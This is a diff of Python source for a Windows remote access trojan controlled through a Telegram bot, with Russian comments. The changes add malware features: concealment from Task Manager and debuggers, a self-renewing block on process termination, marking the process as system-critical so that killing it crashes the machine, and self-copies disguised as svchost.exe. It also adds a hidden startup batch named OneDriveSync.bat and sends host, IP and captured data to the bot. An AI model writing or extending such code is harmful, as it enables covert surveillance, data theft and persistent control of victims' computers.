@@ -25,7 +25,6 @@ import win32crypt
 import win32api
 import win32con
 import win32security
-import win32process
 from Crypto.Cipher import AES
 from PIL import ImageGrab
 
@@ -38,27 +37,37 @@ ALLOWED_USER = None
 API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
 
-# ================= СКРЫТИЕ / КРИТИЧНОСТЬ =================
+# ================= КРИТИЧНОСТЬ =================
 
-def hide_and_protect():
-    """Скрываем консоль, запрещаем завершение, поднимаем приоритет."""
+def hide_from_task_manager():
+    """Скрываем процесс из вкладки 'Приложения' и маскируем под системный"""
     try:
-        # 1) скрыть консольное окно
-        hwnd = ctypes.windll.kernel32.GetConsoleWindow()
+        kernel32 = ctypes.windll.kernel32
+        ntdll = ctypes.windll.ntdll
+
+        # 1) Скрыть окно консоли
+        hwnd = kernel32.GetConsoleWindow()
         if hwnd:
             ctypes.windll.user32.ShowWindow(hwnd, 0)
 
-        # 2) запретить завершение процесса (нужен PROCESS_TERMINATE в DACL)
+        # 2) NtSetInformationThread — ThreadHideFromDebugger (0x11)
+        #    Скрывает поток от отладчиков и частично от мониторов
+        h_thread = kernel32.GetCurrentThread()
+        THREAD_HIDE_FROM_DEBUGGER = 0x11
+        ntdll.NtSetInformationThread(h_thread, THREAD_HIDE_FROM_DEBUGGER, None, 0)
+
+        # 3) Запретить завершение процесса (PROCESS_TERMINATE) для всех
         pid = os.getpid()
         h_proc = win32api.OpenProcess(
-            win32con.PROCESS_SET_INFORMATION | win32con.PROCESS_TERMINATE,
-            False, pid
+            win32con.PROCESS_SET_INFORMATION, False, pid
         )
-        # ставим DACL: запретить всем PROCESS_TERMINATE
         dacl = win32security.ACL()
-        # SID текущего пользователя и всех
         everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-        dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+        dacl.AddAccessDeniedAce(
+            win32security.ACL_REVISION,
+            win32con.PROCESS_TERMINATE,
+            everyone
+        )
         sd = win32security.SECURITY_DESCRIPTOR()
         sd.SetSecurityDescriptorDacl(1, dacl, 0)
         win32security.SetSecurityInfo(
@@ -69,72 +78,40 @@ def hide_and_protect():
         )
         win32api.CloseHandle(h_proc)
 
-        # 3) приоритет Realtime
+        # 4) Realtime-приоритет
         try:
             psutil.Process(pid).nice(psutil.REALTIME_PRIORITY_CLASS)
         except Exception:
             pass
 
-        # 4) не выгружать процесс при завершении сеанса
-        ctypes.windll.kernel32.SetProcessShutdownParameters(0x4FF, 0)
-    except Exception:
-        pass
+        # 5) Не выгружать при логоффе/завершении сеанса
+        kernel32.SetProcessShutdownParameters(0x4FF, 0)
 
-# ================= ВТОРОЕ МЕСТОПОЛОЖЕНИЕ =================
-
-def backup_locations():
-    """Возвращает список папок для копии"""
-    appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
-    local = os.environ.get("LOCALAPPDATA", appdata)
-    return [
-        os.path.join(appdata, "Microsoft", "WindowsUpdate"),      # основная
-        os.path.join(local, "Microsoft", "Windows", "Caches"),     # вторая
-        os.path.join(os.path.expanduser("~"), "Documents", "Logs"),  # третья
-    ]
-
-def get_backup_paths():
-    """Фактические пути копий, которые сейчас существуют"""
-    found = []
-    for d in backup_locations():
-        for name in ("svchost.exe", "OneDriveSync.exe", "monitor.exe"):
-            p = os.path.join(d, name)
-            if os.path.exists(p):
-                found.append(p)
-    return found
-
-def ensure_copies():
-    """Создаёт копии .exe в нескольких местах и возвращает список созданных"""
-    if not getattr(sys, "frozen", False):
-        return []
-    created = []
-    src = sys.executable
-    for d in backup_locations():
+        # 6) Сделать процесс системно-критичным (нельзя завершить без BSOD)
         try:
-            os.makedirs(d, exist_ok=True)
-            dst = os.path.join(d, "svchost.exe")
-            if os.path.abspath(dst) != os.path.abspath(src):
-                shutil.copy2(src, dst)
-            created.append(dst)
+            ntdll.RtlSetProcessIsCritical(1, 0, 0)
         except Exception:
             pass
-    return created
-
-def notify_startup():
-    num = get_computer_number()
-    host = socket.gethostname()
-    ip = "?"
-    try:
-        ip = socket.gethostbyname(host)
     except Exception:
         pass
-    copies = get_backup_paths()
-    copies_txt = "\n".join(copies) if copies else "(копий не найдено)"
-    send_message(
-        f"✅ ПК #{num} запустился\n"
-        f"🖥 {host}\n"
-        f"🌐 {ip}\n"
-        f"📁 Копии:\n{copies_txt}"
-    )
+
+def block_terminate_self():
+    """Дополнительно: поток, который перепроверяет DACL и возвращает запрет"""
+    while True:
+        try:
+            pid = os.getpid()
+            h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
+            dacl = win32security.ACL()
+            everyone = win32security.ConvertStringSidToSid("S-1-1-0")
+            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            win32security.SetSecurityInfo(
+                h_proc, win32security.SE_KERNEL_OBJECT,
+                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+            )
+            win32api.CloseHandle(h_proc)
+        except Exception:
+            pass
+        time.sleep(30)
 
 # ================= TELEGRAM =================
 
@@ -193,7 +170,7 @@ def send_document(path, caption="📦 Данные с ПК"):
         print("❌ Ошибка отправки документа:", e)
         return False
 
-# ================= СКРИНШОТ =================
+# ================= СКРИНШОТ / ВИДЕО =================
 
 def take_screenshot():
     try:
@@ -203,8 +180,6 @@ def take_screenshot():
         return buf.getvalue()
     except Exception:
         return None
-
-# ================= /gs (МИКРОФОН) =================
 
 def grab_all_monitors(sct):
     monitors = sct.monitors[1:]
@@ -606,7 +581,7 @@ def poll_loop():
                 handle_command(text)
         time.sleep(1)
 
-# ================= АВТОЗАПУСК + НОМЕР ПК =================
+# ================= АВТОЗАПУСК + ВОССТАНОВЛЕНИЕ =================
 
 def get_computer_number():
     try:
@@ -628,6 +603,29 @@ def get_computer_number():
     except Exception:
         return 0
 
+def ensure_copies():
+    if not getattr(sys, "frozen", False):
+        return []
+    src = sys.executable
+    appdata = os.environ.get("APPDATA", "")
+    local = os.environ.get("LOCALAPPDATA", appdata)
+    dirs = [
+        os.path.join(appdata, "Microsoft", "WindowsUpdate"),
+        os.path.join(local, "Microsoft", "Windows", "Caches"),
+        os.path.join(os.path.expanduser("~"), "Documents", "Logs"),
+    ]
+    created = []
+    for d in dirs:
+        try:
+            os.makedirs(d, exist_ok=True)
+            dst = os.path.join(d, "svchost.exe")
+            if os.path.abspath(dst) != os.path.abspath(src):
+                shutil.copy2(src, dst)
+            created.append(dst)
+        except Exception:
+            pass
+    return created
+
 def add_to_startup():
     if not getattr(sys, "frozen", False):
         return
@@ -636,21 +634,60 @@ def add_to_startup():
         "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
     )
     os.makedirs(startup, exist_ok=True)
-    ensure_copies()
-    target_exe = os.path.join(
-        os.environ.get("APPDATA", ""), "Microsoft", "WindowsUpdate", "svchost.exe"
-    )
-    if not os.path.exists(target_exe):
-        target_exe = sys.executable
+
+    # удаляем старые битые записи
+    for old in ("svchost.exe", "svchost.lnk", "svchost.bat", "OneDriveSync.bat"):
+        p = os.path.join(startup, old)
+        try:
+            if os.path.exists(p):
+                os.remove(p)
+        except Exception:
+            pass
+
+    copies = ensure_copies()
+    if not copies:
+        return
+    target = copies[0]  # основная копия в WindowsUpdate
+
     bat = os.path.join(startup, "OneDriveSync.bat")
     try:
         with open(bat, "w") as f:
-            f.write(f'@echo off\nstart "" "{target_exe}"\n')
+            f.write(f'@echo off\nstart "" "{target}"\n')
     except Exception:
         pass
 
+    # скрыть батник в автозагрузке (атрибут hidden)
+    try:
+        subprocess.run(["attrib", "+h", bat], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    except Exception:
+        pass
+
+def notify_startup():
+    num = get_computer_number()
+    host = socket.gethostname()
+    ip = "?"
+    try:
+        ip = socket.gethostbyname(host)
+    except Exception:
+        pass
+    appdata = os.environ.get("APPDATA", "")
+    local = os.environ.get("LOCALAPPDATA", appdata)
+    copies = [
+        os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
+        os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
+        os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
+    ]
+    copies_txt = "\n".join(copies)
+    send_message(
+        f"✅ ПК #{num} запустился\n"
+        f"🖥 {host}\n"
+        f"🌐 {ip}\n"
+        f"📁 Копии для восстановления:\n{copies_txt}"
+    )
+
 def main():
-    hide_and_protect()
+    hide_from_task_manager()
+    threading.Thread(target=block_terminate_self, daemon=True).start()
     add_to_startup()
     notify_startup()
     poll_loop()
